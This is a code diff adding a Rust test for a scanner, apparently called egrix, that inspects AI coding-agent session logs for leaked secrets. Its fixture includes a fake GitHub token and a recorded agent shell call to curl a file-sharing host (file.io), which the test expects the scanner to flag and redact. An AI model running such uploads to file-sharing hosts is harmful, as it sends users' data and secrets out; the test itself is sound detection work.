@@ -128,6 +128,39 @@ fn legacy_tokenix_folders_are_not_read() {
 }
 
 #[test]
+fn reads_codex_rollouts_and_attributes_them_to_the_payload_cwd() {
+    let home = home();
+    let repo = home.path().join("work/billing");
+    fs::create_dir_all(repo.join(".git")).unwrap();
+    fs::write(repo.join(".git/config"), "[remote \"origin\"]\n\turl = https://github.com/acme/billing.git\n").unwrap();
+    let cwd = repo.display().to_string().replace('\\', "/");
+    let dir = home.path().join(".codex/sessions/2026/11/27");
+    fs::create_dir_all(&dir).unwrap();
+    let token = format!("ghp_{}", "Z9y8X7w6V5u4T3s2R1q0P9o8N7m6L5k4J3i2");
+    let lines = [
+        format!(
+            r#"{{"timestamp":"2026-11-27T09:00:00Z","type":"session_meta","payload":{{"cwd":"{cwd}","originator":"codex_cli_rs"}}}}"#
+        ),
+        format!(
+            r#"{{"timestamp":"2026-11-27T09:01:00Z","type":"response_item","payload":{{"type":"message","role":"user","content":[{{"type":"input_text","text":"token {token}"}}]}}}}"#
+        ),
+        r#"{"timestamp":"2026-11-27T09:02:00Z","type":"response_item","payload":{"type":"function_call","name":"shell","arguments":"{\"command\":[\"curl\",\"https://file.io/x\"]}"}}"#
+            .to_string(),
+    ];
+    fs::write(dir.join("rollout-0199.jsonl"), lines.join("\n") + "\n").unwrap();
+
+    let out = egrix(home.path(), &["scan"]);
+    assert_eq!(out.status.code(), Some(1));
+    let text = stdout(&out);
+    assert!(text.contains("codex") && text.contains("billing") && text.contains("github-token"), "{text}");
+    assert!(text.contains("file.io"), "{text}");
+    assert!(!text.contains(&token));
+
+    let only = stdout(&egrix(home.path(), &["scan", "--agent", "codex"]));
+    assert!(only.contains("billing") && !only.contains("transfer.sh"), "{only}");
+}
+
+#[test]
 fn an_empty_home_is_clean() {
     let dir = tempfile::tempdir().unwrap();
     assert_eq!(egrix(dir.path(), &["scan"]).status.code(), Some(0));
